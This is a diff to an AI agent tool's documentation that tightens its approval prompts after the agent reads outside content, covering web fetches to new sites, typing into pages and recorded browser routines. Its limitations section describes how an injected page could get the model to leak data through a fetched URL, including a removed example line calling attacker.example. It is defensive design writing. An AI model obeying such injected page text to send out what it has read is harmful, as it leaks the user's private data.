@@ -729,7 +729,8 @@ the model says. This section is what that is, and what it is not.
 
 **After the conversation has read outside content, anything that could send something out asks first.** A web page, a
 tool's reply from a connected service, a subagent's report: once one has been read, the next `shell` command, the next send or
-delete or unrecognised tool of a connected service, opening a site not opened before in the browser, saving a note and
+delete or unrecognised tool of a connected service, opening a site not opened before in the browser, typing into a page, fetching a
+site not read before (or an address with a query string) with `web_fetch`, saving a note and
 starting a subagent, writing a file that would run later by itself (a dotfile such as `.zshrc`, `.ssh`, a login item, a cron entry, a git hook, a CI workflow) and saving a skill all ask, even if you had allowed them, and the prompt says so ("shell (after reading outside content)").
 Reading, drafting, and anything you did not allow in the first place are unchanged. There is no Always button for these
 questions. Two things are exempt on purpose: a rule you wrote in the config (`"shell": "allow"`) is your own explicit choice and
@@ -777,7 +778,7 @@ permissions, and none are planned: it is not a service to host for other people.
 "not authorized" a few minutes apart at most and nothing else; an allowed chat is limited to 30 messages a minute, and
 the whole process to 1,000 requests to the model an hour (`"limits"` in the config; a negative number removes a limit).
 
-**What is not covered.** Reading a web address is not asked about even after outside content, so a page that persuades the model to fetch `https://attacker.example/?d=<something it read>` could carry a little out that way; the guard stops sends, commands, writes that run later and the like, not fetches. An injection that never needs a tool (the model simply tells you something false, or the page convinces
+**What is not covered.** After outside content, `web_fetch` asks before reading a site the conversation has not read from (or a search has not listed), and before any address with a query string; reading on at a site already open, from a plain path, is not asked about, so a page could still have the model fetch `https://that-same-site/<something it read>`. A search query, which goes to the search engine, is not asked about either. An injection that never needs a tool (the model simply tells you something false, or the page convinces
 it to recommend something) is not stopped by any of this. A model asked to read your mail and summarise it will repeat
 what is in it. Approval prompts only help if you read them. Review status is in [SECURITY.md](SECURITY.md).
 
@@ -1711,7 +1712,8 @@ of it, name it, and save. It is then listed under **Tasks, Up next, Routines**, 
   applies at once), looks at each page, and adapts if it changed. It is an ordinary background task or scheduled job: your rules
   that forbid starting work or scheduling apply, quiet hours and **Pause all** hold, and its runs appear under Activity.
 - **What it may do alone.** It may click, type, press keys and choose from lists in the browser without asking, and nothing else that
-  would ask: no shell, files or mail, and nothing that follows something read on a page. A click or keypress that would delete or post is refused
+  would ask: no shell, files or mail, and nothing that follows something read on a page. Since every page it opens counts as something
+  read, typing after that is allowed only for the exact text you typed when recording; anything else a page asks it to type is refused. A click or keypress that would delete or post is refused
   outright, even if your rules would allow it. If a page wants a password or a code it uses `browser_handoff` and asks you to take over.
 
 - **It can suggest a fix, never make one.** While a routine runs on a page that has changed, the agent may finish a step another
